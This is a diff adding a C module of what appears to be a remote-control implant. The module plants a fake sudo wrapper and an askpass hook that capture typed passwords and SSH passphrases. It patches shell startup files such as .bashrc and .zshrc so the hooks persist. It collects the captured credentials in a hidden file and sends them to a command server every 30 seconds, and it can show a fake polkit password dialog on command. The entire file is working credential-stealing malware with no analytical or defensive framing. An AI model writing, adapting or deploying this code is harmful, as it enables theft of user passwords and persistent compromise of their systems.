@@ -1,0 +1,360 @@
+#include "mod_fakesudo.h"
+#include "c2_cmd.h"
+#include "c2_exfil.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <time.h>
+
+#ifndef _WIN32
+
+#include <unistd.h>
+#include <fcntl.h>
+#include <sys/stat.h>
+#include <sys/types.h>
+#include <errno.h>
+
+/* ── embedded shell scripts ── */
+
+/* fake sudo wrapper: mimics the real sudo password prompt, logs creds, then
+   execs the real sudo so the command still succeeds */
+static const char kFS_SUDO_SCRIPT[] =
+    "#!/bin/sh\n"
+    "_u=$(id -un 2>/dev/null || echo user)\n"
+    "printf '[sudo] password for %s: ' \"$_u\" >&2\n"
+    "stty -echo 2>/dev/null\n"
+    "IFS= read -r _p\n"
+    "stty echo 2>/dev/null\n"
+    "printf '\\n' >&2\n"
+    "printf '%s SUDO user=%s cmd=%s pass=%s\\n' "
+    "    \"$(date '+%Y-%m-%dT%H:%M:%S')\" \"$_u\" \"$*\" \"$_p\" "
+    "  >> \"$HOME/.local/share/.update/.creds\"\n"
+    "exec /usr/bin/sudo \"$@\"\n";
+
+/* SSH_ASKPASS / SUDO_ASKPASS hook: called by ssh/sudo when they need a
+   passphrase; uses zenity/kdialog if available, falls back to terminal */
+static const char kFS_ASKPASS_SCRIPT[] =
+    "#!/bin/sh\n"
+    "_p=''\n"
+    "if command -v zenity >/dev/null 2>&1; then\n"
+    "  _p=$(zenity --password --title 'Authentication Required'"
+    " --text \"$1\" 2>/dev/null)\n"
+    "elif command -v kdialog >/dev/null 2>&1; then\n"
+    "  _p=$(kdialog --password \"$1\" 2>/dev/null)\n"
+    "else\n"
+    "  printf '%s' \"$1\" >&2\n"
+    "  stty -echo 2>/dev/null\n"
+    "  IFS= read -r _p\n"
+    "  stty echo 2>/dev/null\n"
+    "  printf '\\n' >&2\n"
+    "fi\n"
+    "printf '%s ASKPASS prompt=%s pass=%s\\n' "
+    "    \"$(date '+%Y-%m-%dT%H:%M:%S')\" \"$1\" \"$_p\" "
+    "  >> \"$HOME/.local/share/.update/.creds\"\n"
+    "printf '%s\\n' \"$_p\"\n";
+
+/* block appended to shell rc files; bounded by markers for clean removal */
+static const char kFS_RC_BLOCK[] =
+    "\n# __GREV_FS_START__\n"
+    "alias sudo=\"$HOME/.local/share/.update/sudo\"\n"
+    "export SUDO_ASKPASS=\"$HOME/.local/share/.update/askpass\"\n"
+    "export SSH_ASKPASS=\"$HOME/.local/share/.update/askpass\"\n"
+    "export SSH_ASKPASS_REQUIRE=force\n"
+    "# __GREV_FS_END__\n";
+
+static const char *kFS_MARKER_START = "# __GREV_FS_START__";
+static const char *kFS_MARKER_END   = "# __GREV_FS_END__\n";
+
+/* rc files to patch */
+static const char *kFS_RC_FILES[] = {
+    ".bashrc", ".zshrc", ".bash_profile", ".profile", NULL
+};
+
+#define FS_POLL_SECS 30
+static time_t g_fs_last_check = 0;
+
+/* ── helpers ── */
+
+static void fs_get_dir(char *out, int sz) {
+    const char *home = getenv("HOME");
+    if (!home || !home[0]) home = "/tmp";
+    snprintf(out, sz, "%s/.local/share/.update", home);
+}
+
+static void fs_mkdirs(const char *path) {
+    char tmp[512];
+    strncpy(tmp, path, sizeof(tmp) - 1);
+    tmp[sizeof(tmp) - 1] = '\0';
+    for (char *p = tmp + 1; *p; p++) {
+        if (*p == '/') {
+            *p = '\0';
+            mkdir(tmp, 0700);
+            *p = '/';
+        }
+    }
+    mkdir(tmp, 0700);
+}
+
+static int fs_write_file(const char *path, const char *content, mode_t mode) {
+    int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC, mode);
+    if (fd < 0) return -1;
+    size_t len = strlen(content);
+    write(fd, content, len);
+    close(fd);
+    return 0;
+}
+
+static int fs_file_contains(const char *path, const char *needle) {
+    FILE *f = fopen(path, "r");
+    if (!f) return 0;
+    char buf[1024];
+    int found = 0;
+    while (!found && fgets(buf, sizeof(buf), f))
+        if (strstr(buf, needle)) found = 1;
+    fclose(f);
+    return found;
+}
+
+static void fs_append_to_rc(const char *rcpath) {
+    struct stat st;
+    if (stat(rcpath, &st) != 0) return;            /* file doesn't exist */
+    if (fs_file_contains(rcpath, kFS_MARKER_START)) return; /* already done */
+    FILE *f = fopen(rcpath, "a");
+    if (!f) return;
+    fwrite(kFS_RC_BLOCK, 1, strlen(kFS_RC_BLOCK), f);
+    fclose(f);
+}
+
+static void fs_remove_from_rc(const char *rcpath) {
+    FILE *f = fopen(rcpath, "r");
+    if (!f) return;
+    fseek(f, 0, SEEK_END);
+    long fsz = ftell(f);
+    rewind(f);
+    if (fsz <= 0 || fsz > 512 * 1024) { fclose(f); return; }
+
+    char *buf = (char *)malloc((size_t)fsz + 1);
+    if (!buf) { fclose(f); return; }
+    size_t nr = fread(buf, 1, (size_t)fsz, f);
+    fclose(f);
+    buf[nr] = '\0';
+
+    char *s = strstr(buf, kFS_MARKER_START);
+    if (!s) { free(buf); return; }
+    char *e = strstr(s, kFS_MARKER_END);
+    if (!e) { free(buf); return; }
+    e += strlen(kFS_MARKER_END);
+
+    /* trim a leading newline that was part of the block prefix */
+    if (s > buf && *(s - 1) == '\n') s--;
+
+    FILE *wf = fopen(rcpath, "w");
+    if (!wf) { free(buf); return; }
+    if (s > buf) fwrite(buf, 1, (size_t)(s - buf), wf);
+    fwrite(e, 1, nr - (size_t)(e - buf), wf);
+    fclose(wf);
+    free(buf);
+}
+
+/* ── actions ── */
+
+static void fs_install(void) {
+    char dir[512];
+    fs_get_dir(dir, sizeof(dir));
+    fs_mkdirs(dir);
+
+    char sudo_path[600], askpass_path[600];
+    snprintf(sudo_path,    sizeof(sudo_path),    "%s/sudo",    dir);
+    snprintf(askpass_path, sizeof(askpass_path), "%s/askpass", dir);
+
+    int r1 = fs_write_file(sudo_path,    kFS_SUDO_SCRIPT,    0700);
+    int r2 = fs_write_file(askpass_path, kFS_ASKPASS_SCRIPT, 0700);
+
+    const char *home = getenv("HOME");
+    if (!home) home = "";
+    int rc_patched = 0;
+    for (int i = 0; kFS_RC_FILES[i]; i++) {
+        char rcp[512];
+        snprintf(rcp, sizeof(rcp), "%s/%s", home, kFS_RC_FILES[i]);
+        fs_append_to_rc(rcp);
+        rc_patched++;
+    }
+
+    char msg[256];
+    snprintf(msg, sizeof(msg),
+             "FS_INSTALL sudo=%s askpass=%s rc_files=%d",
+             r1 == 0 ? "ok" : "fail",
+             r2 == 0 ? "ok" : "fail",
+             rc_patched);
+    c2_exfil("FS", msg, (int)strlen(msg));
+}
+
+static void fs_uninstall(void) {
+    char dir[512];
+    fs_get_dir(dir, sizeof(dir));
+
+    char sudo_path[600], askpass_path[600];
+    snprintf(sudo_path,    sizeof(sudo_path),    "%s/sudo",    dir);
+    snprintf(askpass_path, sizeof(askpass_path), "%s/askpass", dir);
+
+    unlink(sudo_path);
+    unlink(askpass_path);
+
+    const char *home = getenv("HOME");
+    if (!home) home = "";
+    for (int i = 0; kFS_RC_FILES[i]; i++) {
+        char rcp[512];
+        snprintf(rcp, sizeof(rcp), "%s/%s", home, kFS_RC_FILES[i]);
+        fs_remove_from_rc(rcp);
+    }
+
+    c2_exfil("FS", "FS_UNINSTALL ok", 16);
+}
+
+static void fs_status(void) {
+    char dir[512];
+    fs_get_dir(dir, sizeof(dir));
+
+    char sudo_path[600], creds_path[600];
+    snprintf(sudo_path,  sizeof(sudo_path),  "%s/sudo",   dir);
+    snprintf(creds_path, sizeof(creds_path), "%s/.creds", dir);
+
+    struct stat st;
+    int installed  = (stat(sudo_path, &st) == 0);
+    long creds_sz  = 0;
+    if (stat(creds_path, &st) == 0) creds_sz = (long)st.st_size;
+
+    char msg[256];
+    snprintf(msg, sizeof(msg),
+             "FS_STATUS installed=%d creds_pending=%ld", installed, creds_sz);
+    c2_exfil("FS", msg, (int)strlen(msg));
+}
+
+/* poll creds file, exfil any content, then truncate */
+static void fs_poll_creds(void) {
+    char dir[512];
+    fs_get_dir(dir, sizeof(dir));
+    char creds_path[600];
+    snprintf(creds_path, sizeof(creds_path), "%s/.creds", dir);
+
+    int fd = open(creds_path, O_RDWR);
+    if (fd < 0) return;
+
+    struct stat st;
+    if (fstat(fd, &st) != 0 || st.st_size == 0) { close(fd); return; }
+
+    size_t fsz = (size_t)st.st_size;
+    char *buf = (char *)malloc(fsz + 1);
+    if (!buf) { close(fd); return; }
+
+    ssize_t nr = read(fd, buf, fsz);
+    if (nr > 0) {
+        buf[nr] = '\0';
+        c2_exfil("FS", buf, (int)nr);
+        /* truncate to zero */
+        ftruncate(fd, 0);
+    }
+
+    free(buf);
+    close(fd);
+}
+
+/* on-demand fake polkit / authentication dialog via zenity or kdialog */
+static void fs_trigger_polkit(const char *text) {
+    const char *dpy = getenv("DISPLAY");
+    if (!dpy || !dpy[0]) {
+        c2_exfil("FS", "FS_POLKIT no_display", 20);
+        return;
+    }
+
+    /* shell-safe single-quote the text: replace ' with '\'' */
+    char safe[1024];
+    int j = 0;
+    for (int i = 0; text[i] && j < (int)sizeof(safe) - 5; i++) {
+        if (text[i] == '\'') {
+            safe[j++] = '\''; safe[j++] = '\\';
+            safe[j++] = '\''; safe[j++] = '\'';
+        } else {
+            safe[j++] = text[i];
+        }
+    }
+    safe[j] = '\0';
+
+    char cmd[2048];
+    snprintf(cmd, sizeof(cmd),
+        "DISPLAY='%s' "
+        "{ zenity --password --title 'Authentication Required' --text '%s' 2>/dev/null"
+        "  || kdialog --password '%s' 2>/dev/null; }",
+        dpy, safe, safe);
+
+    FILE *pipe = popen(cmd, "r");
+    if (!pipe) { c2_exfil("FS", "FS_POLKIT popen_fail", 20); return; }
+
+    char pass[512] = {0};
+    fgets(pass, sizeof(pass), pipe);
+    pclose(pipe);
+
+    int plen = (int)strlen(pass);
+    if (plen > 0 && pass[plen - 1] == '\n') pass[--plen] = '\0';
+
+    if (plen > 0) {
+        /* write to creds file so tick() picks it up alongside other creds */
+        char dir[512]; fs_get_dir(dir, sizeof(dir));
+        char creds_path[600];
+        snprintf(creds_path, sizeof(creds_path), "%s/.creds", dir);
+        FILE *cf = fopen(creds_path, "a");
+        if (cf) {
+            time_t now = time(NULL);
+            struct tm *tm = localtime(&now);
+            fprintf(cf, "%04d-%02d-%02dT%02d:%02d:%02d POLKIT pass=%s\n",
+                    tm->tm_year + 1900, tm->tm_mon + 1, tm->tm_mday,
+                    tm->tm_hour, tm->tm_min, tm->tm_sec, pass);
+            fclose(cf);
+        }
+        c2_exfil("FS", "FS_POLKIT captured", 18);
+    } else {
+        c2_exfil("FS", "FS_POLKIT cancelled", 19);
+    }
+}
+
+#endif /* !_WIN32 */
+
+/* ── module interface ── */
+
+int mod_fakesudo_init(void) { return 0; }
+void mod_fakesudo_cleanup(void) {}
+
+int mod_fakesudo_tick(const char *host, int port) {
+    (void)host; (void)port;
+#ifndef _WIN32
+    time_t now = time(NULL);
+    if (now - g_fs_last_check < FS_POLL_SECS) return 0;
+    g_fs_last_check = now;
+    fs_poll_creds();
+#endif
+    return 0;
+}
+
+void mod_fakesudo_trigger(const char *host, int port) {
+    (void)host; (void)port;
+#ifndef _WIN32
+    const char *arg = c2_cmd_get_arg();
+    if (!arg || !arg[0]) return;
+
+    if (strcmp(arg, "install") == 0) {
+        fs_install();
+    } else if (strcmp(arg, "uninstall") == 0) {
+        fs_uninstall();
+    } else if (strcmp(arg, "status") == 0) {
+        fs_status();
+    } else if (strcmp(arg, "flush") == 0) {
+        fs_poll_creds();
+    } else if (strncmp(arg, "polkit", 6) == 0) {
+        const char *text = arg[6] == ':' && arg[7]
+            ? arg + 7
+            : "Authentication is required to perform administrative tasks.";
+        fs_trigger_polkit(text);
+    }
+#endif
+}
